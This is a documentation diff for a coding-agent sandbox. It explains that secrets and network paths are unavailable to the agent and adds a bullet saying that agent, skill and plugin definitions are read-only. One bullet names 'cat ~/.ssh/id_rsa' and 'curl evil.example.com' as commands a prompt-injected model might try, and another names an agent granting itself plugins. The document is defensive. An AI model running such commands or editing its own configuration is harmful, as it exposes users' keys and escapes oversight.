@@ -28,6 +28,7 @@ In many coding harnesses, you choose between two bad options: click "Allow" doze
 **How this benefits you:**
 - **Zero approval fatigue.** The agent runs tests, edits files, and inspects git history without nagging you on every command.
 - **No YOLO trade-off.** Even if a prompt injection or a confused model tries `cat ~/.ssh/id_rsa` or `curl evil.example.com`, those secrets and network paths simply aren't there.
+- **An agent cannot rewrite its own definition.** `agents/`, `skills/`, `events/`, `plugins/` and `ansi.toml` are read-only inside the sandbox, so an agent cannot grant itself a plugin or point its model at another endpoint. You change them from your own terminal; see [`[sandbox]`](models-and-environment.md#what-a-session-cannot-write-sandbox).
 - **Reproducible project toolchains.** You can drop an OCI image (`rust:1-slim`, `python:3.12-slim`, `node:22-slim`, or your team's image) and OS packages into `ansi.toml` so the agent has the exact build environment your project expects — while `/cache` keeps builds fast across runs.
 
 ## 2. An agent is a durable session
